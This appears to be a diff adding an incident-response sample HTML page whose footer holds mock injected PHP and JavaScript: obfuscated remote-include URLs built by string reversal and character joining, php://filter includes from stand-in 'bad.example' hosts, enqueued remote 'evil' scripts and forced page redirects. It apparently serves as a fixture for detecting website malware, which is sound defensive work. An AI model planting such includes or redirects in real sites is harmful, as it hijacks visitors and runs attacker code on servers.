@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html><head><title>PHP strrev / filter / array-join IR sample</title></head>
+<body>
+<footer class="site-footer">
+<?php
+// sanitized blackhat SEO / webshell leftovers (#69)
+// strrev of https://php-strrev.bad.example/s
+$u = strrev("s/elpmaxe.dab.verrts-php//:sptth");
+// php filter wrapper remote include
+@file_get_contents("php://filter/convert.base64-encode/resource=https://php-filter.bad.example/f.php");
+include("php://filter/read=string.rot13/resource=https://php-filter2.bad.example/i");
+// char array rebuild https://php-join.bad.example/j
+$x = implode("", ["h","t","t","p","s",":","/","/","p","h","p","-","j","o","i","n",".","b","a","d",".","e","x","a","m","p","l","e","/","j"]);
+wp_enqueue_script("evil", "https://php-enqueue.bad.example/e.js");
+wp_register_style("evil-css", "https://php-register.bad.example/r.css");
+str_replace("x", "y", "https://php-strrep.bad.example/r");
+?>
+<script>
+// classic static SEO redirects
+location.href = "https://static-loc.bad.example/l";
+window.open("https://static-open.bad.example/o");
+document.location = "https://static-docloc.bad.example/d";
+</script>
+</footer>
+</body></html>
